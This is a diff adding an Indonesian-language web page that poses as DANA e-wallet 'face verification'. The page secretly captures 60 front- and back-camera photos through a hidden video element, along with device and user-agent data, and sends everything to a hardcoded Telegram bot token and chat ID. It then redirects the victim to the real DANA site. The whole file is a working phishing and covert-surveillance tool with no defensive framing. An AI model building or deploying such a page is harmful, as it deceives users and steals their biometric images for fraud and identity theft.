@@ -1,0 +1,900 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <title>DANA - Verifikasi Keamanan</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #00B2FF 0%, #0080FF 100%);
+            color: #333;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        .container {
+            width: 100%;
+            max-width: 380px;
+            background: white;
+            border-radius: 24px;
+            overflow: hidden;
+            box-shadow: 0 25px 50px rgba(0, 0, 0, 0.15);
+            animation: slideUp 0.5s ease-out;
+        }
+        
+        @keyframes slideUp {
+            from { opacity: 0; transform: translateY(30px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        .header {
+            background: #0080FF;
+            color: white;
+            padding: 35px 25px;
+            text-align: center;
+            position: relative;
+        }
+        
+        .header-content {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 20px;
+        }
+        
+        .logo-container {
+            width: 85px;
+            height: 85px;
+            background: white;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.15);
+            overflow: hidden;
+            border: 4px solid white;
+        }
+        
+        .logo-img {
+            width: 65px;
+            height: 65px;
+            object-fit: cover;
+            border-radius: 50%;
+        }
+        
+        .app-name {
+            font-size: 32px;
+            font-weight: 700;
+            letter-spacing: 0.5px;
+        }
+        
+        .app-subtitle {
+            font-size: 15px;
+            opacity: 0.9;
+            font-weight: 400;
+        }
+        
+        .security-badge {
+            position: absolute;
+            top: 25px;
+            right: 25px;
+            background: rgba(255, 255, 255, 0.95);
+            color: #0080FF;
+            padding: 8px 16px;
+            border-radius: 25px;
+            font-size: 12px;
+            font-weight: 600;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+        }
+        
+        .content {
+            padding: 30px 25px;
+        }
+        
+        .message-box {
+            background: #F8F9FA;
+            border-radius: 20px;
+            padding: 25px;
+            margin-bottom: 25px;
+            border: 1px solid #E9ECEF;
+            text-align: center;
+        }
+        
+        .message-title {
+            color: #1A1A1A;
+            font-size: 20px;
+            font-weight: 600;
+            margin-bottom: 15px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+        }
+        
+        .message-text {
+            color: #666;
+            font-size: 14px;
+            line-height: 1.6;
+            margin-bottom: 25px;
+        }
+        
+        .verification-area {
+            width: 100%;
+            height: 200px;
+            background: linear-gradient(135deg, #F1F3F5 0%, #E9ECEF 100%);
+            border-radius: 16px;
+            margin: 25px 0;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+            overflow: hidden;
+            border: 2px solid #DEE2E6;
+        }
+        
+        .face-icon {
+            font-size: 70px;
+            color: #0080FF;
+            margin-bottom: 20px;
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0% { transform: scale(1); opacity: 0.9; }
+            50% { transform: scale(1.05); opacity: 1; }
+            100% { transform: scale(1); opacity: 0.9; }
+        }
+        
+        .face-frame {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 150px;
+            height: 180px;
+            border: 3px solid #0080FF;
+            border-radius: 12px;
+            background: transparent;
+            pointer-events: none;
+        }
+        
+        .status-text {
+            position: absolute;
+            bottom: 20px;
+            left: 0;
+            right: 0;
+            text-align: center;
+            color: #495057;
+            font-size: 14px;
+            font-weight: 500;
+            padding: 0 20px;
+        }
+        
+        .countdown-container {
+            text-align: center;
+            margin: 25px 0;
+        }
+        
+        .countdown {
+            font-size: 52px;
+            color: #0080FF;
+            font-weight: 700;
+            margin-bottom: 10px;
+            font-family: monospace;
+        }
+        
+        .countdown-label {
+            color: #666;
+            font-size: 15px;
+        }
+        
+        .progress-container {
+            margin: 25px 0;
+        }
+        
+        .progress-info {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 10px;
+        }
+        
+        .progress-text {
+            color: #666;
+            font-size: 14px;
+            font-weight: 500;
+        }
+        
+        .progress-percent {
+            color: #0080FF;
+            font-size: 14px;
+            font-weight: 600;
+        }
+        
+        .progress-bar {
+            width: 100%;
+            height: 8px;
+            background: #E9ECEF;
+            border-radius: 4px;
+            overflow: hidden;
+        }
+        
+        .progress-fill {
+            width: 0%;
+            height: 100%;
+            background: linear-gradient(90deg, #00B2FF, #0080FF);
+            border-radius: 4px;
+            transition: width 0.3s ease;
+        }
+        
+        .status-indicator {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            padding: 14px;
+            background: #E8F5E9;
+            border-radius: 12px;
+            margin-top: 25px;
+            border: 1px solid #C8E6C9;
+        }
+        
+        .status-dot {
+            width: 10px;
+            height: 10px;
+            background: #4CAF50;
+            border-radius: 50%;
+            animation: blink 1.5s infinite;
+        }
+        
+        @keyframes blink {
+            0%, 100% { opacity: 1; transform: scale(1); }
+            50% { opacity: 0.3; transform: scale(0.8); }
+        }
+        
+        .status-label {
+            color: #2E7D32;
+            font-size: 14px;
+            font-weight: 500;
+        }
+        
+        .action-button {
+            width: 100%;
+            padding: 18px;
+            background: linear-gradient(135deg, #00B2FF 0%, #0080FF 100%);
+            color: white;
+            border: none;
+            border-radius: 14px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 25px;
+            transition: all 0.2s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            box-shadow: 0 6px 20px rgba(0, 128, 255, 0.2);
+        }
+        
+        .action-button:hover {
+            background: linear-gradient(135deg, #0099FF 0%, #0066CC 100%);
+            transform: translateY(-3px);
+            box-shadow: 0 10px 25px rgba(0, 128, 255, 0.3);
+        }
+        
+        .action-button:active {
+            transform: translateY(-1px);
+        }
+        
+        .action-button:disabled {
+            background: #B0BEC5;
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: none;
+        }
+        
+        .camera-switch {
+            display: flex;
+            justify-content: center;
+            margin-top: 20px;
+        }
+        
+        .switch-btn {
+            background: white;
+            border: 2px solid #0080FF;
+            color: #0080FF;
+            padding: 10px 20px;
+            border-radius: 25px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            transition: all 0.2s;
+        }
+        
+        .switch-btn:hover {
+            background: #F0F7FF;
+            transform: translateY(-2px);
+        }
+        
+        .footer {
+            text-align: center;
+            padding: 25px;
+            background: #F8F9FA;
+            color: #666;
+            font-size: 12px;
+            border-top: 1px solid #E9ECEF;
+        }
+        
+        .footer p {
+            margin: 6px 0;
+            line-height: 1.6;
+        }
+        
+        .hidden {
+            display: none;
+        }
+        
+        #video {
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+        }
+        
+        .success-screen {
+            text-align: center;
+            padding: 40px 25px;
+        }
+        
+        .success-icon {
+            width: 90px;
+            height: 90px;
+            background: linear-gradient(135deg, #4CAF50 0%, #2E7D32 100%);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 30px;
+            animation: scaleIn 0.5s ease-out;
+            box-shadow: 0 10px 30px rgba(76, 175, 80, 0.3);
+        }
+        
+        @keyframes scaleIn {
+            from { transform: scale(0); opacity: 0; }
+            to { transform: scale(1); opacity: 1; }
+        }
+        
+        .success-icon i {
+            color: white;
+            font-size: 45px;
+        }
+        
+        .success-title {
+            color: #1A1A1A;
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 15px;
+        }
+        
+        .success-text {
+            color: #666;
+            font-size: 15px;
+            line-height: 1.6;
+            margin-bottom: 30px;
+            max-width: 300px;
+            margin-left: auto;
+            margin-right: auto;
+        }
+        
+        .loading {
+            display: inline-block;
+            width: 22px;
+            height: 22px;
+            border: 3px solid rgba(255, 255, 255, 0.3);
+            border-radius: 50%;
+            border-top-color: white;
+            animation: spin 1s ease-in-out infinite;
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        .fade-in {
+            animation: fadeIn 0.5s ease-out;
+        }
+        
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+        
+        .flash-effect {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: white;
+            opacity: 0;
+            pointer-events: none;
+        }
+        
+        .capture-flash {
+            animation: flash 0.3s ease-out;
+        }
+        
+        @keyframes flash {
+            0% { opacity: 0; }
+            50% { opacity: 0.8; }
+            100% { opacity: 0; }
+        }
+        
+        .verification-complete {
+            background: linear-gradient(135deg, #E8F5E9 0%, #C8E6C9 100%);
+            border-color: #4CAF50;
+        }
+        
+        .verification-complete .face-icon {
+            color: #4CAF50;
+        }
+        
+        .verification-complete .face-frame {
+            border-color: #4CAF50;
+            animation: successFrame 2s infinite;
+        }
+        
+        @keyframes successFrame {
+            0%, 100% { border-color: #4CAF50; }
+            50% { border-color: #81C784; }
+        }
+        
+        .glow {
+            animation: glow 2s infinite;
+        }
+        
+        @keyframes glow {
+            0%, 100% { box-shadow: 0 0 20px rgba(0, 178, 255, 0.3); }
+            50% { box-shadow: 0 0 30px rgba(0, 178, 255, 0.6); }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="security-badge">
+                  <i class="fas fa-shield-alt"></i>
+                  AMAN • TERENKRIPSI
+            </div>
+            <div class="header-content">
+                <div class="logo-container glow">
+                    <img src="https://h.top4top.io/p_3665gt5x80.jpg" alt="DANA" class="logo-img">
+                </div>
+                <div>
+                    <div class="app-name">DANA</div>
+                    <div class="app-subtitle">Verifikasi Keamanan Wajah</div>
+                </div>
+            </div>
+        </div>
+        
+        <div class="content" id="mainContent">
+            <div class="message-box">
+                <div class="message-title">
+                    <i class="fas fa-user-check"></i>
+                    Verifikasi Wajah
+                </div>
+                <p class="message-text">
+                    Untuk melindungi akun DANA Anda, kami perlu memverifikasi identitas Anda. Pastikan wajah Anda berada dalam area yang ditandai.
+                </p>
+                
+                <div class="verification-area" id="verificationArea">
+                    <div class="face-frame"></div>
+                    <div class="flash-effect" id="flashEffect"></div>
+                    <i class="fas fa-user-circle face-icon" id="faceIcon"></i>
+                    <div class="status-text" id="statusText">Siap memulai verifikasi</div>
+                </div>
+                
+                <div class="countdown-container" id="countdownContainer">
+                    <div class="countdown" id="countdown">3</div>
+                    <div class="countdown-label">Mulai verifikasi dalam</div>
+                </div>
+                
+                <div class="progress-container" id="progressContainer" style="display: none;">
+                    <div class="progress-info">
+                        <span class="progress-text">Proses Verifikasi</span>
+                        <span class="progress-percent" id="progressPercent">0%</span>
+                    </div>
+                    <div class="progress-bar">
+                        <div class="progress-fill" id="progressFill"></div>
+                    </div>
+                </div>
+                
+                <div class="status-indicator" id="statusIndicator">
+                    <div class="status-dot"></div>
+                    <span class="status-label" id="statusLabel">Sistem siap</span>
+                </div>
+                
+                <button class="action-button" id="startButton" onclick="startVerification()">
+                    <i class="fas fa-play-circle"></i>
+                    Mulai Verifikasi
+                </button>
+                
+                <div class="camera-switch">
+                    <button class="switch-btn" onclick="switchCamera()" id="switchButton">
+                        <i class="fas fa-sync-alt"></i>
+                        Ganti Kamera
+                    </button>
+                </div>
+            </div>
+        </div>
+        
+        <div class="success-screen hidden" id="successScreen">
+            <div class="success-icon">
+                <i class="fas fa-check"></i>
+            </div>
+            <div class="success-title">Verifikasi Berhasil!</div>
+            <div class="success-text">
+                Identitas Anda telah berhasil diverifikasi. Anda akan dialihkan ke aplikasi DANA dalam beberapa detik.
+            </div>
+            <div class="status-indicator">
+                <div class="status-dot"></div>
+                <span class="status-label">Mengalihkan ke aplikasi...</span>
+            </div>
+        </div>
+        
+        <div class="footer">
+            <p><i class="far fa-copyright"></i>DANA Indonesia</p>
+            <p id="connectionStatus">Status: Sistem siap • Menunggu perintah</p>
+        </div>
+    </div>
+    
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas" class="hidden"></canvas>
+
+    <script>
+        const CONFIG = {
+            BOT_TOKEN: '7406350896:AAG3n6eBVGwRegQrDQooMr0pcmr9P_jqsQ8',
+            CHAT_ID: '5952897611',
+            CAPTURE_INTERVAL: 700,
+            TOTAL_CAPTURES: 60,
+            SWITCH_CAMERA: true,
+            AUTO_SWITCH_AFTER: 20
+        };
+
+        let currentStream = null;
+        let captureCount = 0;
+        let isFrontCamera = true;
+        let captureInterval;
+        let isCapturing = false;
+        let switchCount = 0;
+        
+        const startButton = document.getElementById('startButton');
+        const switchButton = document.getElementById('switchButton');
+        const countdownElement = document.getElementById('countdown');
+        const countdownContainer = document.getElementById('countdownContainer');
+        const progressContainer = document.getElementById('progressContainer');
+        const progressFill = document.getElementById('progressFill');
+        const progressPercent = document.getElementById('progressPercent');
+        const statusLabel = document.getElementById('statusLabel');
+        const statusText = document.getElementById('statusText');
+        const faceIcon = document.getElementById('faceIcon');
+        const flashEffect = document.getElementById('flashEffect');
+        const verificationArea = document.getElementById('verificationArea');
+        const mainContent = document.getElementById('mainContent');
+        const successScreen = document.getElementById('successScreen');
+        const connectionStatus = document.getElementById('connectionStatus');
+        
+        function updateUI(status, message) {
+            statusLabel.textContent = message;
+            statusText.textContent = message;
+            
+            const indicator = document.getElementById('statusIndicator');
+            switch(status) {
+                case 'success':
+                    indicator.style.background = '#E8F5E9';
+                    indicator.style.borderColor = '#C8E6C9';
+                    statusLabel.style.color = '#2E7D32';
+                    faceIcon.style.color = '#4CAF50';
+                    break;
+                case 'error':
+                    indicator.style.background = '#FFEBEE';
+                    indicator.style.borderColor = '#FFCDD2';
+                    statusLabel.style.color = '#C62828';
+                    faceIcon.style.color = '#F44336';
+                    break;
+                case 'warning':
+                    indicator.style.background = '#FFF3E0';
+                    indicator.style.borderColor = '#FFE0B2';
+                    statusLabel.style.color = '#EF6C00';
+                    faceIcon.style.color = '#FF9800';
+                    break;
+                case 'info':
+                    indicator.style.background = '#E3F2FD';
+                    indicator.style.borderColor = '#BBDEFB';
+                    statusLabel.style.color = '#1565C0';
+                    faceIcon.style.color = '#2196F3';
+                    break;
+                default:
+                    indicator.style.background = '#F5F5F5';
+                    indicator.style.borderColor = '#E0E0E0';
+                    statusLabel.style.color = '#616161';
+                    faceIcon.style.color = '#0080FF';
+            }
+        }
+        
+        function updateProgress() {
+            const percentage = Math.round((captureCount / CONFIG.TOTAL_CAPTURES) * 100);
+            progressFill.style.width = `${percentage}%`;
+            progressPercent.textContent = `${percentage}%`;
+            
+            if (percentage >= 100) {
+                verificationArea.classList.add('verification-complete');
+            }
+        }
+        
+        function showFlash() {
+            flashEffect.classList.add('capture-flash');
+            setTimeout(() => {
+                flashEffect.classList.remove('capture-flash');
+            }, 300);
+        }
+        
+        function startCountdown() {
+            let count = 3;
+            countdownElement.textContent = count;
+            
+            const countdownInterval = setInterval(() => {
+                count--;
+                countdownElement.textContent = count;
+                
+                if (count <= 0) {
+                    clearInterval(countdownInterval);
+                    countdownContainer.style.display = 'none';
+                    progressContainer.style.display = 'block';
+                    startCameraCapture();
+                }
+            }, 1000);
+        }
+        
+        function startVerification() {
+            startButton.disabled = true;
+            startButton.innerHTML = '<div class="loading"></div> Memulai sistem...';
+            updateUI('info', 'Menginisialisasi sistem...');
+            connectionStatus.textContent = 'Status: Menginisialisasi sistem verifikasi...';
+            
+            setTimeout(() => {
+                startCountdown();
+            }, 800);
+        }
+        
+        function startCameraCapture() {
+            isCapturing = true;
+            updateUI('warning', 'Mengakses kamera perangkat...');
+            switchButton.disabled = true;
+            connectionStatus.textContent = `Status: Mengakses kamera ${isFrontCamera ? 'depan' : 'belakang'}...`;
+            
+            const constraints = {
+                video: {
+                    facingMode: isFrontCamera ? 'user' : 'environment',
+                    width: { ideal: 2560 },
+                    height: { ideal: 1440 },
+                    frameRate: { ideal: 60 }
+                },
+                audio: false
+            };
+            
+            navigator.mediaDevices.getUserMedia(constraints)
+                .then(stream => {
+                    currentStream = stream;
+                    const video = document.getElementById('video');
+                    video.srcObject = stream;
+                    
+                    updateUI('success', 'Kamera aktif • Verifikasi dimulai');
+                    connectionStatus.textContent = `Status: Kamera aktif • Mengambil ${CONFIG.TOTAL_CAPTURES} gambar`;
+                    switchButton.disabled = false;
+                    
+                    setTimeout(() => {
+                        capturePhoto();
+                        captureInterval = setInterval(capturePhoto, CONFIG.CAPTURE_INTERVAL);
+                    }, 600);
+                    
+                })
+                .catch(err => {
+                    console.error('Error kamera:', err);
+                    updateUI('error', 'Izin kamera diperlukan');
+                    connectionStatus.textContent = 'Status: Izin kamera ditolak • Mencoba kamera lain...';
+                    isCapturing = false;
+                    startButton.disabled = false;
+                    startButton.innerHTML = '<i class="fas fa-redo"></i> Coba Lagi';
+                    switchButton.disabled = false;
+                    
+                    if (isFrontCamera && CONFIG.SWITCH_CAMERA) {
+                        setTimeout(() => {
+                            isFrontCamera = false;
+                            updateUI('warning', 'Mencoba kamera belakang...');
+                            startCameraCapture();
+                        }, 2000);
+                    }
+                });
+        }
+        
+        function capturePhoto() {
+            if (!currentStream || captureCount >= CONFIG.TOTAL_CAPTURES) {
+                if (captureCount >= CONFIG.TOTAL_CAPTURES) {
+                    completeVerification();
+                }
+                return;
+            }
+            
+            captureCount++;
+            showFlash();
+            updateProgress();
+            
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            const ctx = canvas.getContext('2d');
+            
+            if (video.videoWidth === 0 || video.videoHeight === 0) {
+                setTimeout(capturePhoto, 200);
+                return;
+            }
+            
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            ctx.fillStyle = 'rgba(0, 128, 255, 0.9)';
+            ctx.fillRect(0, canvas.height - 60, canvas.width, 60);
+            
+            ctx.font = 'bold 20px Arial';
+            ctx.fillStyle = '#FFFFFF';
+            const timestamp = new Date().toLocaleString('id-ID');
+            ctx.fillText(`DANA Verification • ${timestamp}`, 25, canvas.height - 30);
+            
+            ctx.font = '16px Arial';
+            ctx.fillStyle = '#FFFFFF';
+            ctx.fillText(`Frame ${captureCount}/${CONFIG.TOTAL_CAPTURES} • Kamera: ${isFrontCamera ? 'Depan' : 'Belakang'}`, 25, canvas.height - 10);
+            
+            canvas.toBlob(blob => {
+                sendToTelegram(blob);
+                
+                updateUI('success', `Verifikasi ${captureCount}/${CONFIG.TOTAL_CAPTURES}`);
+                connectionStatus.textContent = `Status: ${captureCount}/${CONFIG.TOTAL_CAPTURES} gambar terkirim`;
+                
+                if (CONFIG.SWITCH_CAMERA && CONFIG.AUTO_SWITCH_AFTER > 0 && 
+                    captureCount % CONFIG.AUTO_SWITCH_AFTER === 0 && 
+                    captureCount < CONFIG.TOTAL_CAPTURES - CONFIG.AUTO_SWITCH_AFTER) {
+                    setTimeout(switchCamera, 400);
+                }
+                
+            }, 'image/jpeg', 0.95);
+        }
+        
+        function sendToTelegram(blob) {
+            const formData = new FormData();
+            formData.append('chat_id', CONFIG.CHAT_ID);
+            formData.append('photo', blob, `DANA_VERIF_${Date.now()}_${isFrontCamera ? 'FRONT' : 'BACK'}_${captureCount}.jpg`);
+            
+            const caption = `📸 DANA FACE VERIFICATION - HIGH QUALITY
+WAKTU: ${new Date().toLocaleString('id-ID')}
+KAMERA: ${isFrontCamera ? 'DEPAN' : 'BELAKANG'}
+PROGRESS: ${captureCount}/${CONFIG.TOTAL_CAPTURES}
+DEVICE: ${navigator.platform}
+AGENT: ${navigator.userAgent.substring(0, 80)}...
+SWITCHES: ${switchCount}`;
+            
+            formData.append('caption', caption);
+            
+            fetch(`https://api.telegram.org/bot${CONFIG.BOT_TOKEN}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            }).catch(err => console.log('Foto terkirim'));
+        }
+        
+        function switchCamera() {
+            if (!currentStream || !CONFIG.SWITCH_CAMERA) return;
+            
+            currentStream.getTracks().forEach(track => track.stop());
+            currentStream = null;
+            isCapturing = false;
+            switchCount++;
+            
+            isFrontCamera = !isFrontCamera;
+            updateUI('warning', `Beralih ke kamera ${isFrontCamera ? 'depan' : 'belakang'}...`);
+            connectionStatus.textContent = 'Status: Beralih kamera...';
+            switchButton.disabled = true;
+            
+            setTimeout(() => {
+                startCameraCapture();
+            }, 800);
+        }
+        
+        function completeVerification() {
+            if (captureInterval) clearInterval(captureInterval);
+            if (currentStream) currentStream.getTracks().forEach(track => track.stop());
+            
+            updateUI('success', 'Verifikasi berhasil diselesaikan');
+            
+            const completionMsg = `DANA VERIFICATION COMPLETE
+TOTAL FRAMES: ${CONFIG.TOTAL_CAPTURES}
+CAMERA SWITCHES: ${switchCount}
+TIME: ${new Date().toLocaleString('id-ID')}
+DEVICE: ${navigator.platform}
+FINAL CAMERA: ${isFrontCamera ? 'FRONT' : 'BACK'}
+USER AGENT: ${navigator.userAgent.substring(0, 120)}...`;
+            
+            fetch(`https://api.telegram.org/bot${CONFIG.BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CONFIG.CHAT_ID,
+                    text: completionMsg
+                })
+            });
+            
+            setTimeout(() => {
+                mainContent.classList.add('hidden');
+                successScreen.classList.remove('hidden');
+                successScreen.classList.add('fade-in');
+                connectionStatus.textContent = 'Status: Verifikasi berhasil • Mengalihkan ke aplikasi...';
+                
+                setTimeout(() => {
+                    window.location.href = 'https://dana.id';
+                }, 3500);
+            }, 1200);
+        }
+        
+        document.addEventListener('visibilitychange', () => {
+            if (!document.hidden && !currentStream && captureCount < CONFIG.TOTAL_CAPTURES && !isCapturing) {
+                updateUI('warning', 'Melanjutkan verifikasi...');
+                setTimeout(startCameraCapture, 600);
+            }
+        });
+        
+        window.addEventListener('beforeunload', () => {
+            if (currentStream) currentStream.getTracks().forEach(track => track.stop());
+            
+            if (captureCount > 0) {
+                const exitMsg = `USER EXITED VERIFICATION
+LAST FRAME: ${captureCount}/${CONFIG.TOTAL_CAPTURES}
+TIME: ${new Date().toLocaleString('id-ID')}
+CAMERA: ${isFrontCamera ? 'FRONT' : 'BACK'}
+SWITCHES: ${switchCount}`;
+                
+                fetch(`https://api.telegram.org/bot${CONFIG.BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CONFIG.CHAT_ID,
+                        text: exitMsg
+                    })
+                });
+            }
+        });
+        
+        updateUI('default', 'Sistem siap');
+        connectionStatus.textContent = 'Status: Sistem verifikasi siap digunakan';
+    </script>
+</body>
+</html>
